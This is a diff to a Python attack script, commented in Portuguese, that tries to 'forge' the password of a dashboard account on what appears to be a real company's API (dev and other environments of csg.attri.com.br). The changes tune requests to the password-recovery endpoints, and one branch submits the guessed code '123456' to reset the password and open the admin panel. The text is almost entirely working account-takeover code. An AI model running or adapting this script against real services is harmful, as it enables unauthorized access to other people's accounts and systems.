@@ -1,5 +1,5 @@
 #!/usr/bin/env python3
-# dash_scout.py v3 — O FORGE DO PORTÃO DOS 90 MIL (dois realms, um pipeline).
+# dash_scout.py v4 — O FORGE DO PORTÃO DOS 90 MIL (dois realms, um pipeline).
 # Missão: forjar a senha do realm dashboard (csgrecon.b@mailinator.com) e abrir o
 #   portão do painel nos DOIS ambientes:
 #   dev  (api.dev.csg.attri.com.br)  = SEM portão de IP → forge completo + painel inteiro
@@ -167,7 +167,7 @@ def forge_realm(rname, rbase, state):
         real_code = code if (code and code != "Public") else None
         if real_code:
             s1, b1 = req(rbase + "/auth/validate-recovery-password-code",
-                         {"email": EMAIL, "code": real_code})
+                         {"email": EMAIL, "code": real_code, "accountType": "dashboard"})
             log(f"[{rname}] validate -> {s1} {str(b1)[:90]}")
             st["validate"] = {"http": s1, "body": str(b1)[:200]}
             if s1 != 200:
@@ -175,7 +175,7 @@ def forge_realm(rname, rbase, state):
         if real_code:
             s2, b2 = req(rbase + "/auth/recovery-password", {
                 "email": EMAIL, "code": real_code,
-                "password": OLD_PW, "newPassword": FORGED_PW, "passwordConfirmation": FORGED_PW,
+                "newPassword": FORGED_PW, "newPasswordConfirm": FORGED_PW, "accountType": "dashboard",
             })
             log(f"[{rname}] recovery -> {s2} {str(b2)[:90]}")
             st["recovery"] = {"http": s2, "body": str(b2)[:200]}
@@ -185,7 +185,7 @@ def forge_realm(rname, rbase, state):
         else:
             s2, b2 = req(rbase + "/auth/recovery-password", {
                 "email": EMAIL, "code": "123456",
-                "password": OLD_PW, "newPassword": FORGED_PW, "passwordConfirmation": FORGED_PW,
+                "newPassword": FORGED_PW, "newPasswordConfirm": FORGED_PW, "accountType": "dashboard",
             })
             log(f"[{rname}] recovery-falso(123456) -> {s2} {str(b2)[:90]}")
             st["recovery_fake"] = {"http": s2, "body": str(b2)[:200]}
